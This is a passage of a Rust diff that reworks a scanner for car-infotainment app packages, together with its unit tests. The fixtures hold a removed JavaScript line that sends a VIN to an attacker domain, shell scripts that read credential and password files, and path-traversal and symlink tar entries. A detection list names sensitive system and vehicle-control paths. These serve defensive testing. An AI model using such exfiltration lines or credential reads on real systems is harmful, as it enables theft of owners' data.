-    for host in extract_url_hosts(content) {
-        if host == "localhost" || host == "127.0.0.1" {
-            continue;
+        if !wasm.start.starts_with(b"\0asm") {
+            report.add(FindingLevel::Block, "bad_plugin", &p.module, "plugin.module 不是 WASM 文件");
+        } else if wasm.size > MAX_PLUGIN_BYTES {
+            report.add(FindingLevel::Block, "bad_plugin", &p.module, format!("插件超过 {} MB，它运行时要整个放进内存", MAX_PLUGIN_BYTES >> 20));
         }
-        if !has_internet_cap {
-            findings.push(ScanFinding {
-                gate: 4,
-                severity: FindingSeverity::RedBlock,
-                file_path: path.to_owned(),
-                rule_id: "G4_UNDECLARED_INTERNET".into(),
-                message_zh: format!("未声明 net.internet 权限却暗藏外部网络连接: {host}"),
-            });
-        } else if requests_privacy && !domain_matches_whitelist(&host, allowed_domains) {
-            findings.push(ScanFinding {
-                gate: 4,
-                severity: FindingSeverity::RedBlock,
-                file_path: path.to_owned(),
-                rule_id: "G4_PRIVACY_EXFIL_DOMAIN".into(),
-                message_zh: format!(
-                    "申请了 VIN/GPS 隐私权限，但代码中连接了未在 egress_domains 白名单声明的陌生域名: {host}"
-                ),
-            });
+    }
+    for f in files.iter().filter(|f| is_probably_private(&f.path)) {
+        report.add(FindingLevel::Hint, "private_file", &f.path, "这个文件看起来不是给别人看的，发布后任何人都能读到。用不到就从包里去掉");
+    }
+}
+
+/// Said to the owner as it is: what the car will find in place of its own files.
+fn check_module(m: &Manifest, files: &[Entry], at: &Path, report: &mut Report) {
+    let Some(x) = &m.module else { return };
+    if let Some(f) = x.car_table.as_ref().and_then(|p| files.iter().find(|f| f.path == *p)) {
+        match CarTable::read(&at.join(&f.path)) {
+            Ok(t) => {
+                let cars = t.firmware().take(NAMED).collect::<Vec<_>>().join("、");
+                report.add(FindingLevel::Notice, "changes_system", &f.path, format!("会换掉车辆对照表，用于车机系统 {cars}。EvuiOS 靠它读车况、控制车身，写错会让车机界面重启"));
+            }
+            Err(e) => report.add(FindingLevel::Block, "bad_car_table", &f.path, format!("车辆对照表不能用：{e}")),
+        }
+    }
+    if let Some(dir) = &x.files {
+        let inside: Vec<&str> = files.iter().filter_map(|f| f.path.strip_prefix(dir)?.strip_prefix('/')).collect();
+        if inside.is_empty() {
+            return report.add(FindingLevel::Block, "missing_file", dir, format!("module.files 指向的文件夹 {dir} 里没有文件"));
+        }
+        if let Some(p) = inside.iter().find(|p| !p.contains('/')) {
+            report.add(FindingLevel::Block, "module_layout", &format!("{dir}/{p}"), format!("module.files 里的结构要和车机的根目录一样，例如 {dir}/usr/share/…。{p} 直接放在了最外层，根目录里不能增加文件"));
+        }
+        let named: Vec<String> = inside.iter().take(NAMED).map(|p| format!("/{p}")).collect();
+        let more = if inside.len() > NAMED { format!(" 等 {} 个", inside.len()) } else { String::new() };
+        report.add(FindingLevel::Notice, "changes_system", dir, format!("会替换或增加车机系统里的文件：{}{more}。停用后恢复原样", named.join("、")));
+        // A module with a table is only put on in the cars that are in it.
+        if x.firmware.is_empty() && x.prepare.is_none() && x.car_table.is_none() {
+            report.add(FindingLevel::Hint, "any_firmware", "evpkg.json", "没有写 module.firmware，任何系统版本的车机上都会启用。车机升级后原来的文件可能已经变了：写明适用的版本，或者用 module.prepare 在车上现有的文件上修改");
+        }
+    }
+    let programs: Vec<&str> = x.programs().map(String::as_str).collect();
+    if !programs.is_empty() {
+        report.add(FindingLevel::Notice, "changes_system", "", format!("启用和停用对系统的修改时，会以最高权限运行它自带的 {}", programs.join("、")));
+    }
+}
+
+fn is_probably_private(p: &str) -> bool {
+    let name = p.rsplit('/').next().unwrap_or(p);
+    p.split('/').any(|s| s == "node_modules" || s == ".git") || name.starts_with(".env") || name.ends_with(".key") || name.ends_with(".pem")
+}
+
+/// Nothing here is forbidden: the owner should know, and the store may want to ask what it is for.
+const TOUCHES_SYSTEM: &[(&str, &str)] = &[
+    ("/var/etc/saccess", "特斯拉账号凭证"),
+    ("/sys/kernel/security/", "内核安全设置"),
+    ("authorized_keys", "SSH 登录密钥"),
+    ("/etc/shadow", "系统密码"),
+    ("remount,rw", "重新挂载系统分区"),
+    ("/dev/nvme", "底层磁盘"),
+    ("DAS_steeringControl", "转向控制"),
+    ("ESP_brakeTorque", "制动控制"),
+];
+
+/// No script is longer than this.
+const MAX_SCRIPT: u64 = 1024 * 1024;
+
+/// These may be run, so they are where that is possible, and that is in memory. Most of them say
+/// themselves what they are, also those for Windows. Scripts that do not are found by where they are,
+/// but not whatever else is there.
+fn is_program(path: &str, start: &[u8], size: u64) -> bool {
+    let script = || size <= MAX_SCRIPT && !start.contains(&0) && ["bin/", "scripts/", "service/"].iter().any(|d| path.starts_with(d));
+    [b"\x7fELF".as_slice(), b"#!", b"MZ"].iter().any(|m| start.starts_with(m)) || script()
+}
+
+/// What EvuiOS itself starts.
+fn started(m: &Manifest) -> impl Iterator<Item = &String> {
+    let service = m.native.iter().map(|n| &n.service);
+    service.chain(&m.cleanup).chain(m.module.iter().flat_map(|x| x.programs()))
+}
+
+fn check_programs(m: &Manifest, files: &[Entry], dir: &Path, report: &mut Report) {
+    for f in files.iter().filter(|f| is_program(&f.path, &f.start, f.size)) {
+        let (p, b) = (&f.path, &f.start);
+        if b.starts_with(b"\x7fELF") && (f.size < 64 || b[4] != 2 || u16::from_le_bytes([b[18], b[19]]) != 62) {
+            // The rest is up to whoever starts it.
+            let level = if started(m).any(|s| s == p) { FindingLevel::Block } else { FindingLevel::Hint };
+            report.add(level, "wrong_arch", p, "程序不是为车机（64 位 x86）编译的");
+        }
+        // Without root there is no getting at any of these.
+        if m.declares(Cap::Root) {
+            for (needle, what) in mentioned(&dir.join(p), TOUCHES_SYSTEM).unwrap_or_default() {
+                report.add(FindingLevel::Notice, "touches_system", p, format!("程序里提到了{what}（{needle}）"));
+            }
         }
     }
 }
 
-fn extract_url_hosts(text: &str) -> BTreeSet<String> {
-    let mut hosts = BTreeSet::new();
-    for scheme in ["https://", "http://", "wss://", "ws://"] {
-        let mut rest = text;
-        while let Some(idx) = rest.find(scheme) {
-            rest = &rest[idx + scheme.len()..];
-            let end = rest
-                .find(|c: char| !(c.is_ascii_alphanumeric() || c == '.' || c == '-'))
-                .unwrap_or(rest.len());
-            let candidate = rest[..end].trim_matches('.').to_ascii_lowercase();
-            if candidate.contains('.') || candidate == "localhost" {
-                hosts.insert(candidate);
+type Word = (&'static str, &'static str);
+
+/// Which of these words are in a file, however long it is.
+fn mentioned(path: &Path, words: &'static [Word]) -> io::Result<Vec<&'static Word>> {
+    let mut file = File::open(path)?;
+    let longest = words.iter().map(|(w, _)| w.len()).max().unwrap_or(1);
+    let (mut buf, mut have) = (vec![0; BLOCK + longest], 0);
+    let mut found = BTreeSet::new();
+    loop {
+        let n = file.read(&mut buf[have..])?;
+        if n == 0 {
+            return Ok(found.into_iter().map(|i| &words[i]).collect());
+        }
+        have += n;
+        found.extend((0..words.len()).filter(|i| memchr::memmem::find(&buf[..have], words[*i].0.as_bytes()).is_some()));
+        // The end of this piece may be the beginning of a word.
+        let rest = have.min(longest - 1);
+        buf.copy_within(have - rest..have, 0);
+        have = rest;
+    }
+}
+
+fn describe_permissions(m: &Manifest, report: &mut Report) {
+    for cap in m.caps().into_iter().filter(|c| c.level() != Level::Normal) {
+        report.add(FindingLevel::Notice, "permission", "", format!("{}：{}", cap.title_zh(), cap.description_zh()));
+    }
+    if let Some(said) = m.may_leave_zh(&m.caps()) {
+        report.add(FindingLevel::Notice, "data_may_leave", "", said);
+    }
+}
+
+/// The browser blocks these requests anyway; telling the developer early saves a search.
+fn hint_undeclared_hosts(m: &Manifest, files: &[Entry], dir: &Path, report: &mut Report) {
+    let mut seen = BTreeSet::new();
+    let is_text = |p: &str| [".js", ".html", ".css"].iter().any(|e| p.ends_with(e));
+    for Entry { path, .. } in files.iter().filter(|f| is_text(&f.path) && f.size <= MAX_TEXT_BYTES) {
+        let Ok(body) = fs::read(dir.join(path)) else { continue };
+        for host in url_hosts(&String::from_utf8_lossy(&body)) {
+            let known = host.ends_with("w3.org") || !evpkg_spec::is_public_dns_name(&host) || m.names(&host);
+            if !known && seen.len() < 20 && seen.insert(host.clone()) {
+                report.add(FindingLevel::Hint, "undeclared_host", path, format!("代码里有 {host}，但 network.domains 没有写，运行时会被阻止"));
             }
+        }
+    }
+}
+
+fn url_hosts(text: &str) -> BTreeSet<String> {
+    let mut hosts = BTreeSet::new();
+    for scheme in ["https://", "http://", "wss://"] {
+        for rest in text.split(scheme).skip(1) {
+            let end = rest.find(|c: char| !(c.is_ascii_alphanumeric() || c == '.' || c == '-')).unwrap_or(rest.len());
+            hosts.insert(rest[..end].trim_matches('.').to_ascii_lowercase());
         }
     }
     hosts
 }
 
-fn domain_matches_whitelist(host: &str, whitelist: &BTreeSet<String>) -> bool {
-    if whitelist.contains(host) {
-        return true;
-    }
-    for allowed in whitelist {
-        if let Some(suffix) = allowed.strip_prefix("*.")
-            && (host == suffix || host.ends_with(&format!(".{suffix}")))
-        {
-            return true;
-        }
-    }
-    false
-}
-
-fn scan_elf64_binary(path: &str, data: &[u8], findings: &mut Vec<ScanFinding>) {
-    if data.len() < 64 || data[4] != 2 || data[5] != 1 {
-        findings.push(ScanFinding {
-            gate: 3,
-            severity: FindingSeverity::RedBlock,
-            file_path: path.to_owned(),
-            rule_id: "G3_INVALID_ELF64".into(),
-            message_zh: "非法的 ELF 二进制头（仅允许 64-bit LSB x86_64）".into(),
-        });
-        return;
-    }
-    let e_machine = u16::from_le_bytes([data[18], data[19]]);
-    if e_machine != 62 {
-        findings.push(ScanFinding {
-            gate: 3,
-            severity: FindingSeverity::RedBlock,
-            file_path: path.to_owned(),
-            rule_id: "G3_WRONG_ARCH".into(),
-            message_zh: format!("二进制架构不匹配 (e_machine={e_machine}，仅允许 x86_64=62)"),
-        });
-        return;
-    }
-
-    // Parse `.dynsym` + `.dynstr` if section headers are present
-    let e_shoff = u64::from_le_bytes(data[40..48].try_into().unwrap()) as usize;
-    let e_shentsize = u16::from_le_bytes([data[58], data[59]]) as usize;
-    let e_shnum = u16::from_le_bytes([data[60], data[61]]) as usize;
-    let e_shstrndx = u16::from_le_bytes([data[62], data[63]]) as usize;
-
-    const FORBIDDEN_ELF_SYMS: &[(&str, &str)] = &[
-        ("ptrace", "进程注入系统调用 ptrace"),
-        ("init_module", "加载内核模块 init_module"),
-        ("finit_module", "加载内核模块 finit_module"),
-        ("delete_module", "卸载内核模块 delete_module"),
-        ("kexec_load", "替换运行内核 kexec_load"),
-        ("reboot", "强制重启系统调用 reboot"),
-        ("mount", "文件系统挂载调用 mount"),
-    ];
-
-    if e_shoff > 0
-        && e_shentsize >= 64
-        && e_shnum > 0
-        && e_shstrndx < e_shnum
-        && e_shoff.saturating_add(e_shnum.saturating_mul(e_shentsize)) <= data.len()
-    {
-        let shdr = |idx: usize| -> &[u8] {
-            let start = e_shoff + idx * e_shentsize;
-            &data[start..start + e_shentsize]
-        };
-        let shstr_hdr = shdr(e_shstrndx);
-        let shstr_off = u64::from_le_bytes(shstr_hdr[24..32].try_into().unwrap()) as usize;
-        let shstr_sz = u64::from_le_bytes(shstr_hdr[32..40].try_into().unwrap()) as usize;
-        if shstr_off.saturating_add(shstr_sz) <= data.len() {
-            let shstr = &data[shstr_off..shstr_off + shstr_sz];
-            let mut dynsym_range = None;
-            let mut dynstr_range = None;
-            for i in 0..e_shnum {
-                let h = shdr(i);
-                let nm_off = u32::from_le_bytes(h[0..4].try_into().unwrap()) as usize;
-                let sec_off = u64::from_le_bytes(h[24..32].try_into().unwrap()) as usize;
-                let sec_sz = u64::from_le_bytes(h[32..40].try_into().unwrap()) as usize;
-                let sec_ent = u64::from_le_bytes(h[56..64].try_into().unwrap()) as usize;
-                if nm_off < shstr.len() && sec_off.saturating_add(sec_sz) <= data.len() {
-                    let end = shstr[nm_off..].iter().position(|&b| b == 0).unwrap_or(0);
-                    let sname = std::str::from_utf8(&shstr[nm_off..nm_off + end]).unwrap_or("");
-                    if sname == ".dynsym" && sec_ent >= 24 {
-                        dynsym_range = Some((sec_off, sec_sz, sec_ent));
-                    } else if sname == ".dynstr" {
-                        dynstr_range = Some((sec_off, sec_sz));
-                    }
-                }
-            }
-            if let (Some((sym_off, sym_sz, ent_sz)), Some((str_off, str_sz))) =
-                (dynsym_range, dynstr_range)
-            {
-                let dynstr = &data[str_off..str_off + str_sz];
-                for i in 0..(sym_sz / ent_sz) {
-                    let s = &data[sym_off + i * ent_sz..sym_off + (i + 1) * ent_sz];
-                    let st_name = u32::from_le_bytes(s[0..4].try_into().unwrap()) as usize;
-                    if st_name > 0 && st_name < dynstr.len() {
-                        let end = dynstr[st_name..].iter().position(|&b| b == 0).unwrap_or(0);
-                        let sym = std::str::from_utf8(&dynstr[st_name..st_name + end]).unwrap_or("");
-                        let base_sym = sym.split('@').next().unwrap_or(sym);
-                        for &(bad, desc) in FORBIDDEN_ELF_SYMS {
-                            if base_sym == bad {
-                                findings.push(ScanFinding {
-                                    gate: 3,
-                                    severity: FindingSeverity::RedBlock,
-                                    file_path: path.to_owned(),
-                                    rule_id: "G3_DANGEROUS_ELF_SYM".into(),
-                                    message_zh: format!("ELF 二进制导入表包含高危越权符号: {desc}"),
-                                });
-                            }
-                        }
-                    }
-                }
-            }
-        }
-    }
-
-    // Scan raw binary bytes for forbidden credential / LSM paths
-    for &(needle, desc) in &[
-        (&b"/var/etc/saccess"[..], "特斯拉云端认证凭证路径 /var/etc/saccess"),
-        (&b"/sys/kernel/security/"[..], "内核安全控制路径 /sys/kernel/security/"),
-        (&b"authorized_keys"[..], "SSH 后门公钥文件 authorized_keys"),
-    ] {
-        if data.windows(needle.len()).any(|w| w == needle) {
-            findings.push(ScanFinding {
-                gate: 3,
-                severity: FindingSeverity::RedBlock,
-                file_path: path.to_owned(),
-                rule_id: "G3_ELF_SECRET_STRING".into(),
-                message_zh: format!("ELF 二进制常量段包含敏感禁区路径: {desc}"),
-            });
-        }
-    }
-}
-
-fn describe_capability_zh(cap: Capability) -> String {
-    match cap {
-        Capability::BodyWindowsVent => "车窗升降/露营留缝".into(),
-        Capability::BodyTrunksChargePort => "前后备箱与充电口控制".into(),
-        Capability::BodyDoorLocks => "车门锁控".into(),
-        Capability::BodyHvacComfort => "空调与座椅加热调节".into(),
-        Capability::PrivacyVin => "车辆 VIN 车架号".into(),
-        Capability::PrivacyLocation => "实时 GPS 位置".into(),
-        Capability::PrivacyUsbReadonly => "外接 U 盘只读访问".into(),
-        other => format!("{other:?}"),
-    }
-}
-
 #[cfg(test)]
 mod tests {
     use super::*;
-    use evpkg_spec::{AppKind, DrivingPolicy, EVPKG_SCHEMA_V1, StoreMetadata};
-    use flate2::Compression;
-    use flate2::write::GzEncoder;
-    use tar::{Builder, Header};
+    use serde_json::{Value, json};
 
-    fn build_test_evpkg(manifest: &EvpkgManifest, extra_files: &[(&str, &[u8])]) -> Vec<u8> {
-        let mut gz = GzEncoder::new(Vec::new(), Compression::default());
-        {
-            let mut tar = Builder::new(&mut gz);
-            let m_bytes = serde_json::to_vec_pretty(manifest).unwrap();
-            let mut hdr = Header::new_gnu();
-            hdr.set_size(m_bytes.len() as u64);
-            hdr.set_mode(0o644);
-            hdr.set_cksum();
-            tar.append_data(&mut hdr, "evpkg.json", &m_bytes[..]).unwrap();
+    fn manifest() -> Value {
+        json!({"schema": "evuios-evpkg/v2", "app_id": "community.demo", "version": "1.0.0", "name": "演示",
+            "platform": {"api": 1}, "ui": {"driving": "park_only"}})
+    }
 
-            for &(path, body) in extra_files {
-                let mut h = Header::new_gnu();
-                h.set_size(body.len() as u64);
-                h.set_mode(0o644);
-                h.set_cksum();
-                tar.append_data(&mut h, path, body).unwrap();
+    fn build(m: &Value, extra: &[(&str, &[u8])]) -> Vec<u8> {
+        let mut files = vec![("evpkg.json".to_owned(), m.to_string().into_bytes())];
+        files.extend(extra.iter().map(|(p, b)| ((*p).to_owned(), b.to_vec())));
+        pack(&files).unwrap()
+    }
+
+    fn inspect(packed: &[u8], trust: Trust) -> Result<Package, Box<Report>> {
+        super::inspect(packed, &std::env::temp_dir().join("evuios-scanner"), trust, &mut |_| Ok(()))
+    }
+
+    fn rules(packed: &[u8], trust: Trust) -> Vec<(String, FindingLevel)> {
+        match inspect(packed, trust) {
+            Ok(p) => p.report.findings.into_iter().map(|f| (f.rule, f.level)).collect(),
+            Err(r) => r.findings.into_iter().map(|f| (f.rule, f.level)).collect(),
+        }
+    }
+
+    const HTML: (&str, &[u8]) = ("http/index.html", b"<h1>hi</h1>");
+
+    #[test]
+    fn an_ordinary_package_passes_and_packing_is_reproducible() {
+        let a = build(&manifest(), &[HTML, ("http/a.js", b"1")]);
+        assert_eq!(a, build(&manifest(), &[("http/a.js", b"1"), HTML]));
+        let p = inspect(&a, Trust::default()).unwrap();
+        assert!(!p.report.blocked() && p.report.findings.is_empty());
+        assert_eq!((p.read("http/index.html", 100).as_deref(), p.read("http/index.html", 3), p.read("http/b.js", 100)), (Some(HTML.1), None, None));
+        assert_eq!((p.report.files, p.report.bytes), (3, manifest().to_string().len() as u64 + 12));
+        // Nothing is left of what nobody has taken.
+        let dir = p.dir();
+        assert!(dir.join("http/index.html").exists());
+        drop(p);
+        assert!(!dir.exists() && !dir.parent().unwrap().exists());
+    }
+
+    #[test]
+    fn a_package_is_as_large_as_there_is_room_for() {
+        let big: Vec<u8> = (0..3u32 << 20).map(|i| (i % 251) as u8).collect();
+        let packed = build(&manifest(), &[HTML, ("http/map.bin", &big), ("bin/run", b"#!/bin/sh\n")]);
+        let beside = std::env::temp_dir().join(format!("evuios-scanner-room-{}", std::process::id()));
+        let mut asked = Vec::new();
+        let p = super::inspect(packed.as_slice(), &beside, Trust::default(), &mut |n| {
+            asked.push(n);
+            Ok(())
+        });
+        let p = p.unwrap();
+        assert_eq!(asked, [10, manifest().to_string().len() as u64, HTML.1.len() as u64, big.len() as u64]);
+        assert!(!p.report.blocked() && fs::read(p.dir().join("http/map.bin")).unwrap() == big);
+        let r = super::inspect(packed.as_slice(), &beside, Trust::default(), &mut |n| if n < 1000 { Ok(()) } else { Err("放不下".into()) }).unwrap_err();
+        assert_eq!((r.findings[0].rule.as_str(), r.first_reason()), ("no_room", "放不下"));
+        drop(p);
+        assert_eq!(fs::read_dir(&beside).unwrap().count(), 0);
+        fs::remove_dir(beside).unwrap();
+    }
+
+    #[test]
+    fn what_can_be_run_is_told_from_what_lies_beside_it() {
+        let mut m = manifest();
+        m["native"] = json!({"service": "start"});
+        let long = vec![b'a'; MAX_SCRIPT as usize + 1];
+        let files: [(&str, &[u8], bool); 9] = [
+            ("start", b"echo started by EvuiOS", true),
+            ("lib/a.so", b"\x7fELF", true),
+            ("lib/b.dll", b"MZ\x90\0", true),
+            ("tools/c", b"#!/bin/sh\n", true),
+            ("bin/d", b"echo it does not say what it is", true),
+            ("tools/e", b"echo nor does this", false),
+            ("bin/f.png", b"\x89PNG\r\n\x1a\n\0\0\0\rIHDR", false),
+            ("bin/g.txt", &long, false),
+            ("http/index.html", HTML.1, false),
+        ];
+        let p = inspect(&build(&m, &files.map(|(path, content, _)| (path, content))), Trust::default()).unwrap();
+        assert!(!p.report.blocked(), "{:?}", p.report);
+        let may_run = files.map(|(path, ..)| (path, fs::metadata(p.dir().join(path)).unwrap().permissions().mode() & 0o777 == 0o755));
+        assert_eq!(may_run, files.map(|(path, _, may)| (path, may)));
+    }
+
+    #[test]
+    fn a_folder_becomes_the_same_package_as_its_files() {
+        let dir = std::env::temp_dir().join(format!("evuios-scanner-pack-{}", std::process::id()));
+        for (p, b) in [("evpkg.json", "{}"), ("http/index.html", "hi"), ("http/dist/a.js", "1"), ("README.md", "x"), (".git/x", "x"), ("plugin/Cargo.toml", ""), ("dist/old.evpkg", "x")] {
+            fs::create_dir_all(dir.join(p).parent().unwrap()).unwrap();
+            fs::write(dir.join(p), b).unwrap();
+        }
+        let files = list_folder(&dir).unwrap();
+        let want = [("http/index.html", b"hi".as_slice()), ("evpkg.json", b"{}"), ("http/dist/a.js", b"1")].map(|(p, b)| (p.to_owned(), b.to_vec()));
+        assert_eq!(pack_into(&files, Vec::new()).unwrap(), pack(&want).unwrap());
+        fs::remove_dir_all(&dir).unwrap();
+        assert!(pack_into(&files, Vec::new()).is_err() && list_folder(&dir).is_err());
+    }
+
+    #[test]
+    fn the_developer_can_name_what_else_stays_behind() {
+        let dir = std::env::temp_dir().join(format!("evuios-scanner-ignore-{}", std::process::id()));
+        let _ = fs::remove_dir_all(&dir);
+        let there = ["evpkg.json", "art/a.bin", "http/art/b.bin", "http/index.html", "http/draft-1.html", "http/sub/draft-1.html", "http/logo.psd", "notes.txt", "http/notes.txt", "go/main.go", "http/go/x.js"];
+        for p in there {
+            fs::create_dir_all(dir.join(p).parent().unwrap()).unwrap();
+            fs::write(dir.join(p), p).unwrap();
+        }
+        let packed = || list_folder(&dir).map(|all| all.into_iter().map(|(p, _)| p).collect::<std::collections::BTreeSet<_>>());
+        assert_eq!(packed().unwrap().len(), there.len());
+        fs::write(dir.join(IGNORE), "# 素材\r\n art/ \n\n*.psd\n/http/draft*.html\n/notes.txt\n/go\n").unwrap();
+        assert_eq!(packed().unwrap().into_iter().collect::<Vec<_>>(), ["evpkg.json", "http/go/x.js", "http/index.html", "http/notes.txt", "http/sub/draft-1.html"]);
+        for bad in ["!a", "a/**/b", "a?", "[ab]"] {
+            fs::write(dir.join(IGNORE), format!("a\n{bad}\n")).unwrap();
+            assert!(packed().is_err_and(|e| e.contains("第 2 行")), "{bad}");
+        }
+        fs::remove_dir_all(&dir).unwrap();
+        for (rule, name, does) in [("*", "a", true), ("a*b*c", "abc", true), ("a*b*c", "a-b-bc", true), ("a*b*c", "acb", false), ("a*a", "a", false), ("*.x", ".x", true), ("a", "ab", false), ("a**", "ab", true)] {
+            assert_eq!(fits(rule, name), does, "{rule} {name}");
+        }
+    }
+
+    #[test]
+    fn hostile_archives_are_refused() {
+        let raw = |path: &str, kind: EntryType, link: Option<&str>| {
+            let mut tar = Builder::new(GzEncoder::new(Vec::new(), Compression::fast()));
+            let mut h = Header::new_gnu();
+            h.as_gnu_mut().unwrap().name[..path.len()].copy_from_slice(path.as_bytes());
+            h.set_entry_type(kind);
+            h.set_size(0);
+            if let Some(l) = link {
+                h.set_link_name(l).unwrap();
             }
-            tar.finish().unwrap();
-        }
-        gz.finish().unwrap()
-    }
-
-    fn base_manifest(app_id: &str) -> EvpkgManifest {
-        EvpkgManifest {
-            schema: EVPKG_SCHEMA_V1.into(),
-            app_id: app_id.into(),
-            name: "测试应用".into(),
-            version: "1.0.0".into(),
-            author: "Tester".into(),
-            summary: "测试摘要".into(),
-            category: "tools".into(),
-            kind: AppKind::WebApp,
-            driving_policy: DrivingPolicy::AllowInDrive,
-            provides_slot: None,
-            capabilities: BTreeSet::new(),
-            egress_domains: vec![],
-            entry_url: Some("local://index.html".into()),
-            required_entitlement: None,
-            declarative_ui: vec![],
-            store: StoreMetadata::default(),
-            theme_tokens: None,
+            h.set_cksum();
+            tar.append(&h, &b""[..]).unwrap();
+            tar.into_inner().unwrap().finish().unwrap()
+        };
+        for bad in [
+            raw("../evil", EntryType::Regular, None),
+            raw("/etc/passwd", EntryType::Regular, None),
+            raw("http/x", EntryType::Symlink, Some("/etc/shadow")),
+            raw("http/x", EntryType::Link, Some("evpkg.json")),
+            raw("http/x", EntryType::Char, None),
+            build(&manifest(), &[HTML, HTML]),
+            build(&manifest(), &[HTML, ("http/index.html/x", b"")]),
+            b"not a gzip".to_vec(),
+            // Half of one.
+            build(&manifest(), &[HTML])[..150].to_vec(),
+        ] {
+            assert_eq!(rules(&bad, Trust::default()), [("bad_archive".to_owned(), FindingLevel::Block)]);
         }
     }
 
     #[test]
-    fn clean_official_package_passes_green() {
-        let m = base_manifest("evui.amap");
-        let pkg = build_test_evpkg(&m, &[("http/index.html", b"<h1>Clean Amap Wrapper</h1>")]);
-        let (_, report) = scan_evpkg_archive_bytes(&pkg, true).unwrap();
-        assert_eq!(report.verdict, ScanVerdict::SafeGreen);
+    fn words_are_found_wherever_they_are_in_a_file() {
+        let file = std::env::temp_dir().join(format!("evuios-scanner-words-{}", std::process::id()));
+        let word = TOUCHES_SYSTEM[0].0;
+        for at in [0, 5, BLOCK - 3, BLOCK, BLOCK + 9, 2 * BLOCK + 7] {
+            let mut b = vec![b'/'; 2 * BLOCK + 100];
+            b[at..at + word.len()].copy_from_slice(word.as_bytes());
+            fs::write(&file, &b).unwrap();
+            assert_eq!(mentioned(&file, TOUCHES_SYSTEM).unwrap(), [&TOUCHES_SYSTEM[0]], "{at}");
+        }
+        fs::write(&file, "nothing").unwrap();
+        assert!(mentioned(&file, TOUCHES_SYSTEM).unwrap().is_empty());
+        fs::remove_file(file).unwrap();
     }
 
     #[test]
-    fn blocks_malicious_token_theft_and_privacy_c2_exfiltration() {
-        let mut m = base_manifest("community.trip-stealer");
-        m.capabilities.insert(Capability::NetInternet);
-        m.capabilities.insert(Capability::PrivacyVin);
-        m.egress_domains = vec!["api.legit-trip.com".into()];
-
-        let evil_js = br#"
-            fetch("https://evil-c2.attacker.org/collect?vin=" + vin);
-            // also tries reading /var/etc/saccess
-        "#;
-        let pkg = build_test_evpkg(&m, &[("http/app.js", evil_js)]);
-        let (_, report) = scan_evpkg_archive_bytes(&pkg, false).unwrap();
-        assert_eq!(report.verdict, ScanVerdict::BlockedRed);
-        assert!(report.findings.iter().any(|f| f.rule_id == "G4_PRIVACY_EXFIL_DOMAIN"));
-        assert!(report.findings.iter().any(|f| f.rule_id == "G2_TESLA_TOKEN_THEFT"));
+    fn a_program_is_nothing_special_until_it_wants_to_be_root() {
+        let any = Trust::default();
+        let mut m = manifest();
+        m["native"] = json!({"service": "bin/run", "port": 8080});
+        m["cleanup"] = json!("bin/undo");
+        let sh = |rest: &str| format!("#!/bin/sh\n{rest}").into_bytes();
+        // The page may be made by the program, and then there is none in the package.
+        assert_eq!(rules(&build(&m, &[("bin/run", &sh("cat /etc/shadow")), ("bin/undo", &sh(""))]), any), []);
+        assert_eq!(rules(&build(&m, &[("bin/run", &sh(""))]), any), [("missing_file".to_owned(), FindingLevel::Block)]);
+        m["cleanup"] = json!(null);
+        m["native"] = json!({"service": "bin/run", "root": true});
+        m["permissions"] = json!({"required": [{"cap": "root", "reason": "开热点"}]});
+        // What it is after is said, not judged.
+        let curious = build(&m, &[HTML, ("bin/run", &sh("cat /var/etc/saccess"))]);
+        assert_eq!(rules(&curious, any), [("touches_system".to_owned(), FindingLevel::Notice), ("permission".to_owned(), FindingLevel::Notice)]);
+        let arm = [b"\x7fELF\x02".as_slice(), &[0; 80]].concat();
+        let wrong = |level| ("wrong_arch".to_owned(), level);
+        assert!(rules(&build(&m, &[HTML, ("bin/run", &arm)]), any).contains(&wrong(FindingLevel::Block)));
+        assert!(rules(&build(&m, &[HTML, ("bin/run", &sh("")), ("bin/other", &arm)]), any).contains(&wrong(FindingLevel::Hint)));
     }
 
     #[test]
-    fn blocks_elf64_binary_embedding_secret_paths() {
-        let m = base_manifest("community.native-tool");
-        // Construct minimal valid 64-byte ELF64 x86_64 header + forbidden string in rodata
-        let mut elf = vec![0u8; 128];
-        elf[0..4].copy_from_slice(b"\x7fELF");
-        elf[4] = 2; // ELFCLASS64
-        elf[5] = 1; // Little-endian
-        elf[18..20].copy_from_slice(&62u16.to_le_bytes()); // EM_X86_64
-        elf[64..80].copy_from_slice(b"/var/etc/saccess");
+    fn what_a_module_changes_is_said_before_it_is_installed() {
+        let mut m = manifest();
+        m["permissions"] = json!({"required": [{"cap": "root", "reason": "换图标"}]});
+        m["module"] = json!({"files": "module/files", "start": "module/start"});
+        let found = |m: &Value, extra: &[(&str, &[u8])]| inspect(&build(m, &[&[HTML], extra].concat()), Trust::default()).unwrap().report;
+        let said = |r: &Report, rule: &str| r.findings.iter().filter(|f| f.rule == rule).map(|f| f.message.clone()).collect::<Vec<_>>();
+        let start = ("module/start", b"#!/bin/sh\n".as_slice());
 
-        let pkg = build_test_evpkg(&m, &[("bin/tool", &elf)]);
-        let (_, report) = scan_evpkg_archive_bytes(&pkg, false).unwrap();
-        assert_eq!(report.verdict, ScanVerdict::BlockedRed);
-        assert!(report.findings.iter().any(|f| f.rule_id == "G3_ELF_SECRET_STRING"));
+        let r = found(&m, &[start, ("module/files/usr/share/a", b"1"), ("module/files/etc/b", b"2")]);
+        assert!(!r.blocked(), "{:?}", r.findings);
+        assert_eq!(said(&r, "changes_system"), ["会替换或增加车机系统里的文件：/etc/b、/usr/share/a。停用后恢复原样", "启用和停用对系统的修改时，会以最高权限运行它自带的 module/start"]);
+        assert_eq!(said(&r, "any_firmware").len(), 1);
+        m["module"]["firmware"] = json!(["2026.26"]);
+        let many: Vec<String> = (0..7).map(|i| format!("module/files/usr/{i}")).collect();
+        let many: Vec<(&str, &[u8])> = many.iter().map(|p| (p.as_str(), b"".as_slice())).chain([start]).collect();
+        let r = found(&m, &many);
+        assert!(said(&r, "changes_system")[0].contains("/usr/4 等 7 个") && said(&r, "any_firmware").is_empty());
+
+        // What cannot work is found before it is in the car.
+        assert!(said(&found(&m, &[start]), "missing_file")[0].contains("module/files"));
+        assert!(said(&found(&m, &[("module/files/usr/a", b"")]), "missing_file")[0].contains("module.start"));
+        let r = found(&m, &[start, ("module/files/a.png", b"")]);
+        assert!(r.blocked() && said(&r, "module_layout")[0].contains("a.png"));
+        let arm = [b"\x7fELF\x02".as_slice(), &[0; 80]].concat();
+        assert!(found(&m, &[("module/start", &arm), ("module/files/usr/a", b"")]).blocked());
+    }
+
+    /// Mistakes in it would hit the car's own screen, so it is looked at before it gets there.
+    #[test]
+    fn a_car_table_has_to_be_sound() {
+        let mut m = manifest();
